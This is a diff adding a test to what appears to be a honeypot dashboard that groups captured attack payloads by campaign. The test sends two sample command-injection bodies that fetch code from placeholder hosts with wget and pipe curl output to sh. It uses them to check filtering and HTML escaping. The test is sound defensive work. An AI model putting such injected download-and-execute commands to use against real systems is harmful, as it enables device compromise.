@@ -423,3 +423,25 @@ test("every address malware is loaded from is listed once, and none can be opene
   assert.deepEqual([await mostSince(e, 9e9), (await readNewer(e, 1)).length, (await readNewer(e, 9e9)).length], ["", 4, 0]);
   assert.deepEqual(await readSources({ LABYRINTH_DB: d1() }), [], "no table yet");
 });
+
+test("what one campaign sent, from its row on the Campaigns page", async () => {
+  forgetPayloads();
+  const doc = { gangs: [{ id: 3, name: "The <b>crew", first: 1, last: 5, why: ["list"], level: "likely", members: { "203.0.113.9": 5, "198.51.100.9": 5 } }] };
+  const e = env({ CF_ACCOUNT_ID: "a", LABYRINTH_AE_TOKEN: "t", LABYRINTH_KV: { get: async (key) => (key === "labyrinth/gangs" ? structuredClone(doc) : null) } });
+  await visit(post("/goform/one", "x=;wget http://192.0.2.7/mine"), e);
+  await visit(post("/goform/two", "y=;curl http://192.0.2.8/other | sh"), e);
+  const kept = await readPayloads(e);
+  const real = globalThis.fetch;
+  globalThis.fetch = async () => Response.json({ data: kept.map((p) => ({ id: p.id, ip: p.text.includes("mine") ? "203.0.113.9" : "203.0.113.200", n: 1, ms: 5, last: 9 })) });
+  try {
+    const open = async (query) => (await payloads(null, e, { base: "/lab", session: { email: "owner@example.com" }, url: new URL(`https://lab.example/lab/payloads${query}`) })).text();
+    const has = (html) => [/\/mine/.test(html), /\/other/.test(html)];
+    assert.deepEqual(has(await open("")), [true, true]);
+    const one = await open("?campaign=3");
+    assert.deepEqual(has(one), [true, false]);
+    assert.match(one, /Only what The &lt;b&gt;crew sent, as far as it was kept\. <a href="\/lab\/payloads">Show everything/);
+    assert.match(await open("?campaign=77"), /not on the list any more, so this is everything/);
+  } finally {
+    globalThis.fetch = real;
+  }
+});
